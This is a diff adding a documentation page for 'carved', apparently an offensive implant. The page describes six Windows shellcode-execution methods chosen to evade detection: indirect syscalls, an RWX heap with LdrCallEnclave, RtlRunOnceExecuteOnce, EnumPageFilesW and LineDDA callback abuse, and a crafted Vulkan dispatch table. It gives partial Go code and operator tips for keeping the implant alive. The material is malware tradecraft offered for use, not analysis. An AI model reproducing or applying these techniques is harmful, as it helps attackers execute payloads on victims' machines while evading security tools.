@@ -1,0 +1,207 @@
+---
+title: "Shellcode injection: six execution methods"
+description: "Six shellcode methods in carved: enclave, indirect syscalls, RunOnce, EnumPageFiles, LineDDA, and Vulkan API abuse. Specify the method when issuing execute."
+---
+
+carved supports six shellcode execution techniques, each using a different Windows API or mechanism to avoid common detection patterns. Select the method when issuing the `execute` command. The default method when none is specified is `indirect`.
+
+<Warning>
+Shellcode must not call `ExitProcess` or the implant process will terminate. Use a shellcode runner that returns cleanly, or ensure your payload calls `ExitThread` instead.
+</Warning>
+
+## Command format
+
+The `execute` task uses the `ExecuteArgs` struct to select a method:
+
+```go
+type ExecuteArgs struct {
+    Method string `json:"method"`
+}
+```
+
+Pass a JSON argument to the `execute` command:
+
+```json
+{"method": "indirect"}
+```
+
+The raw shellcode bytes are delivered via `task.Data`. All methods share a common RX allocation helper (`allocateRX`) that calls `NtAllocateVirtualMemory` with `PAGE_READWRITE`, copies the shellcode, then calls `NtProtectVirtualMemory` to flip to `PAGE_EXECUTE_READ` — both via indirect syscalls through ntdll gadgets.
+
+## Methods
+
+<Tabs>
+  <Tab title="indirect">
+    **Default method.** Allocates RX memory via indirect syscalls and creates a new thread with `RtlCreateUserThread`.
+
+    <Steps>
+      <Step title="Allocate RW memory">
+        `NtAllocateVirtualMemory` — allocates a `PAGE_READWRITE` region sized to the shellcode.
+      </Step>
+      <Step title="Copy shellcode">
+        Copies shellcode bytes into the allocated region.
+      </Step>
+      <Step title="Flip to RX">
+        `NtProtectVirtualMemory` — changes protection to `PAGE_EXECUTE_READ`.
+      </Step>
+      <Step title="Execute">
+        `RtlCreateUserThread` — creates a new thread in the current process at the shellcode address. The thread handle is closed immediately after creation; execution is asynchronous.
+      </Step>
+    </Steps>
+
+    ```go
+    func IndirectSyscallInject(shellcode []byte) error {
+        baseAddress, err := allocateRX(shellcode)
+        // ...
+        rtlCreateThr := wc.GetFunctionAddress(ntdllBase, wc.GetHash("RtlCreateUserThread"))
+        wc.CallG0(rtlCreateThr, CURRENT_PROCESS, 0, 0, 0, 0, 0, baseAddress, 0,
+            uintptr(unsafe.Pointer(&threadHandle)), 0)
+        // ...
+    }
+    ```
+  </Tab>
+
+  <Tab title="enclave">
+    Obtains an RWX heap from `mscoree.dll` via `GetProcessExecutableHeap`, allocates within it using `vdsutil.dll`'s `VdsHeapAlloc`, and executes via `LdrCallEnclave`.
+
+    <Steps>
+      <Step title="Load DLLs">
+        Loads `mscoree.dll` and `vdsutil.dll` via `LoadLibraryLdr`.
+      </Step>
+      <Step title="Get RWX heap">
+        Calls `GetProcessExecutableHeap` from `mscoree.dll` to obtain a handle to an existing RWX heap.
+      </Step>
+      <Step title="Allocate in the heap">
+        Calls `VdsHeapAlloc` from `vdsutil.dll` to allocate within the RWX heap.
+      </Step>
+      <Step title="Copy shellcode">
+        Copies shellcode bytes into the allocated heap region.
+      </Step>
+      <Step title="Execute">
+        Calls `LdrCallEnclave` from `ntdll.dll` with the shellcode address.
+      </Step>
+    </Steps>
+
+    ```go
+    func EnclaveInject(shellcode []byte) error {
+        vdsBase     := wc.LoadLibraryLdr("vdsutil.dll")
+        mscoreeBase := wc.LoadLibraryLdr("mscoree.dll")
+        mscoreeHeap := wc.GetFunctionAddress(mscoreeBase, wc.GetHash("GetProcessExecutableHeap"))
+        ldrCallEnclave := wc.GetFunctionAddress(ntdllBase, wc.GetHash("LdrCallEnclave"))
+        vdsHeapAlloc   := wc.GetFunctionAddress(vdsBase, wc.GetHash("VdsHeapAlloc"))
+        rwxHeapPtr, _, _    := wc.CallG0(mscoreeHeap)
+        allocatedHeap, _, _ := wc.CallG0(vdsHeapAlloc, rwxHeapPtr, 0x00000008, len(shellcode))
+        // copy + LdrCallEnclave ...
+    }
+    ```
+  </Tab>
+
+  <Tab title="once">
+    Executes shellcode synchronously via `RtlRunOnceExecuteOnce`.
+
+    <Note>
+      This method is synchronous and blocks the implant's task handler until the shellcode returns. Do not use shellcode that calls `ExitProcess` or runs indefinitely.
+    </Note>
+
+    <Steps>
+      <Step title="Allocate RX memory">
+        `NtAllocateVirtualMemory` → copy → `NtProtectVirtualMemory` (`PAGE_EXECUTE_READ`).
+      </Step>
+      <Step title="Execute">
+        `RtlRunOnceExecuteOnce` is called with the shellcode address as the callback. Execution blocks until the shellcode returns.
+      </Step>
+    </Steps>
+
+    ```go
+    func RunOnce(shellcode []byte) error {
+        baseAddress, _ := allocateRX(shellcode)
+        rtlRunOnceExecuteOnce := wc.GetFunctionAddress(ntdllBase,
+            wc.GetHash("RtlRunOnceExecuteOnce"))
+        var runOnceStruct uintptr
+        var context uintptr
+        wc.CallG0(rtlRunOnceExecuteOnce,
+            uintptr(unsafe.Pointer(&runOnceStruct)),
+            baseAddress,
+            uintptr(unsafe.Pointer(&context)))
+        return nil
+    }
+    ```
+  </Tab>
+
+  <Tab title="enumpagefiles">
+    Abuses `EnumPageFilesW` from `kernelbase.dll` by passing the shellcode address as the callback.
+
+    <Note>
+      Synchronous — blocks until the shellcode returns. Do not use shellcode that calls `ExitProcess` or runs indefinitely.
+    </Note>
+
+    <Steps>
+      <Step title="Allocate RX memory">
+        `NtAllocateVirtualMemory` → copy → `NtProtectVirtualMemory` (`PAGE_EXECUTE_READ`).
+      </Step>
+      <Step title="Execute">
+        `EnumPageFilesW` is called with the shellcode address as the callback and `NULL` as the context. The OS calls the callback synchronously.
+      </Step>
+    </Steps>
+
+    ```go
+    func EnumPageFilesW(shellcode []byte) error {
+        baseAddress, _ := allocateRX(shellcode)
+        kernelbaseBase := wc.LoadLibraryLdr("kernelbase.dll")
+        enumPageFilesFunc := wc.GetFunctionAddress(kernelbaseBase,
+            wc.GetHash("EnumPageFilesW"))
+        wc.CallG0(enumPageFilesFunc, baseAddress, 0)
+        return nil
+    }
+    ```
+  </Tab>
+
+  <Tab title="linedda">
+    Abuses `LineDDA` from `gdi32.dll` by passing the shellcode address as the line-drawing callback.
+
+    <Note>
+      Synchronous — blocks until the shellcode returns. Do not use shellcode that calls `ExitProcess` or runs indefinitely.
+    </Note>
+
+    <Steps>
+      <Step title="Allocate RX memory">
+        `NtAllocateVirtualMemory` → copy → `NtProtectVirtualMemory` (`PAGE_EXECUTE_READ`).
+      </Step>
+      <Step title="Execute">
+        `LineDDA` is called with coordinates `(0,0)` to `(1,1)` and the shellcode address as the callback. `gdi32.dll` calls the callback synchronously for each point on the line.
+      </Step>
+    </Steps>
+
+    ```go
+    func LineDDA(shellcode []byte) error {
+        baseAddress, _ := allocateRX(shellcode)
+        gdi32Base    := wc.LoadLibraryLdr("gdi32.dll")
+        lineDDAFunc  := wc.GetFunctionAddress(gdi32Base, wc.GetHash("LineDDA"))
+        wc.CallG0(lineDDAFunc, 0, 0, 1, 1, baseAddress, 0)
+        return nil
+    }
+    ```
+  </Tab>
+
+  <Tab title="vulkan">
+    Executes shellcode via the `vkCreateSamplerYcbcrConversion` function in `vulkan-1.dll` using a crafted dispatch table structure.
+
+    <Steps>
+      <Step title="Allocate RX memory">
+        `NtAllocateVirtualMemory` → copy → `NtProtectVirtualMemory` (`PAGE_EXECUTE_READ`).
+      </Step>
+      <Step title="Load vulkan-1.dll">
+        Attempts to find `vulkan-1.dll` in the loaded module list; loads it via `LoadLibraryLdr` if not already present.
+      </Step>
+      <Step title="Build dispatch table">
+        Constructs an `EG_STR` structure with a known checksum (`0x10ADED040410ADED`) in slot 0 and the shellcode address in slot 132.
+      </Step>
+      <Step title="Execute">
+        Calls `vkCreateSamplerYcbcrConversion` with the crafted structure, which dispatches to the shellcode address via the table.
+      </Step>
+    </Steps>
+
+    <Note>
+      This method requires `vulkan-1.dll` to be present on the target. It will not work on systems without a Vulkan runtime installed.
+    </Note>
+  </Tab>
+</Tabs>
